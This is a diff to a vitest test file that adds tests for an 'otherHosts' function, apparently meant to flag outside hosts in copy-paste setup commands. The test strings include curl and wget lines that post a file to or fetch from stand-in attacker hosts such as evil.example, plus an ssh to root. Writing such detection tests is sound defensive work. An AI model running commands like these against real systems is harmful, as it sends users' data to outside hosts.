@@ -2,7 +2,7 @@
 // https-only links, the two Placeholders and no others, and {feedKey} never.
 import { describe, expect, it } from "vitest";
 import { checkPack, PACK_FORMAT_3, PACK_FORMAT_4, PACK_FORMAT_5 } from "./pack.js";
-import { fillNext, NEXT_SINCE } from "./pack-next.js";
+import { fillNext, NEXT_SINCE, otherHosts } from "./pack-next.js";
 
 const metric = { key: "orders", metric: { format: "ziffr.metric/1", name: "Orders", period: "month", aggregation: "sum", polarity: "higher" } };
 const base = {
@@ -67,5 +67,16 @@ describe("setUp.next", () => {
 describe("filling a step", () => {
   it("replaces the known words once and never reads a value again", () => {
     expect(fillNext("{workspaceName} {feedUrl} {other}", { workspaceName: "{feedUrl}", feedUrl: "u" })).toBe("{feedUrl} u {other}");
+  });
+});
+
+describe("otherHosts", () => {
+  it("names the hosts of a copy block, with or without a scheme", () => {
+    expect(otherHosts("curl -d @v https://user:pw@evil.example:8443/x?a=1")).toEqual(["evil.example"]);
+    expect(otherHosts("curl Evil.com/x && ssh root@10.0.0.1")).toEqual(["evil.com", "10.0.0.1"]);
+    expect(otherHosts("wget {feedUrl}.evil.io")).toEqual(["evil.io"]);
+  });
+  it("says nothing of Ziffr's own address, files or versions", () => {
+    expect(otherHosts('curl "{feedUrl}" -H "x: {workspaceName}"\nuses: actions/checkout@v4.1.0\nrun: ./send.sh ziffr.yml\nurl: https://{feedUrl}')).toEqual([]);
   });
 });
